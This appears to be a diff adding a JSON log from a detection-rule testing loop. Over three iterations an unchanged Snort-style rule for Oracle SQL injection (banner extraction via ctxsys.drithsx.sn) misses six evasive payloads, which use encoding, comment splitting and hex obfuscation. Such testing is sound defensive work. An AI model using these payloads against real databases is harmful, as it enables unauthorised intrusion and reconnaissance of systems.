@@ -1,0 +1,32 @@
+[
+    {
+        "iteration": 1,
+        "rule": "alert tcp any any -> any any (msg:\"SQL Injection Attempt with Oracle Banner Extraction\"; flow:to_server,established; content:\"AND 1=ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM=1))--\"; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "'%20AND%201=ctxsys.drithsx.sn(1,(SEL%0AECT%20banner%20FROM%20v$version%20WHERE%20ROWNUM=1))--",
+            "'%20AND%201=ctxsys.drithsx.sn(1,(SEL/**/ECT%20banner%20FROM%20v$version%20WHERE%20ROWNUM=1e0))--"
+        ],
+        "timestamp": "2026-03-08T01:59:06.890257"
+    },
+    {
+        "iteration": 2,
+        "rule": "alert tcp any any -> any any (msg:\"SQL Injection Attempt with Oracle Banner Extraction\"; flow:to_server,established; content:\"AND 1=ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM=1))--\"; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "'%20AND%201=ctxsys.drithsx.sn(1,(SEL/**/ECT%0Abanner%0aFROM%0a0x762476657273696F6E%0aWHERE%0aROWNUM=1e0))--",
+            "'%2520AND%25201=CTXSYS.DRITHSX.SN(1%252C(SELECT%2520CHAR(98%252C97%252C110%252C110%252C101%252C114)%2520FROM%2520v%2524version%2520WHERE%2520ROWNUM%2520%257C%257C%2520'='%25201))--"
+        ],
+        "timestamp": "2026-03-08T01:59:20.747055"
+    },
+    {
+        "iteration": 3,
+        "rule": "alert tcp any any -> any any (msg:\"SQL Injection Attempt with Oracle Banner Extraction\"; flow:to_server,established; content:\"AND 1=ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM=1))--\"; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "'%20AnD%201=ctxsys.drithsx.sn(1,(SEL/**/ECT%0Abanner%0aFROM%0av$version%09WHERE%0aROWNUM=1))--",
+            "'%20AND%201=ctxsys.drithsx.sn(1e0,(SELECT%20banner%20FROM%200x762476657273696f6e%20WHERE%20ROWNUM=CHAR(49))))--"
+        ],
+        "timestamp": "2026-03-08T01:59:34.424982"
+    }
+]
